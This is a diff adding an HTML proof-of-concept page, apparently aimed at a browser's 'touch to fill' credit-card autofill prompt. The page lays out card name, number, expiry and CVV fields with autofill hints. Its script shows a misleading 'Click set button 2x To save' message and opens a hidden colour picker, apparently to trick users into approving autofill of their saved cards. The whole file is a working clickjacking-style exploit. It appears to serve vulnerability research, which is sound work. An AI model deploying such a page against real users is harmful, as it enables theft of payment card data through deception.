@@ -1,0 +1,83 @@
+
+<!DOCTYPE html>
+<html>
+<head>
+    <title>Touch To Fill Card PoC</title>
+</head>
+<body>
+
+<h1 id="message">Click the Input</h1>
+
+<form autocomplete="on">
+
+    <label>Cardholder Name</label><br>
+    <input
+        type="text"
+        name="cardholder"
+        autocomplete="cc-name"
+        placeholder="Name on card"
+        style="font-size: 30px;"
+    ><br><br>
+
+    <label>Card Number</label><br>
+    <input
+        type="text"
+        name="cardnumber"
+        autocomplete="cc-number"
+        placeholder="Card number"
+        style="font-size: 30px;"
+    ><br><br>
+
+    <label>Expiration Month</label><br>
+    <input
+        type="text"
+        name="expmonth"
+        autocomplete="cc-exp-month"
+        placeholder="MM"
+        style="font-size: 30px;"
+    ><br><br>
+
+    <label>Expiration Year</label><br>
+    <input
+        type="text"
+        name="expyear"
+        autocomplete="cc-exp-year"
+        placeholder="YYYY"
+        style="font-size: 30px;"
+    ><br><br>
+
+    <label>Security Code (CVV)</label><br>
+    <input
+        type="text"
+        name="cvc"
+        autocomplete="cc-csc"
+        placeholder="CVV"
+        style="font-size: 30px;"
+    ><br><br>
+
+</form>
+
+<script>
+const inputs = document.querySelectorAll("input[autocomplete]");
+const message = document.getElementById("message");
+
+const color = document.createElement("input");
+color.type = "color";
+color.style.position = "fixed";
+color.style.opacity = "0";
+
+document.body.appendChild(color);
+
+inputs.forEach((input) => {
+    input.addEventListener("click", () => {
+        message.textContent = "Click set button 2x To save";
+
+        setTimeout(() => {
+            color.showPicker();
+        }, 0);
+    });
+});
+</script>
+
+</body>
+</html>
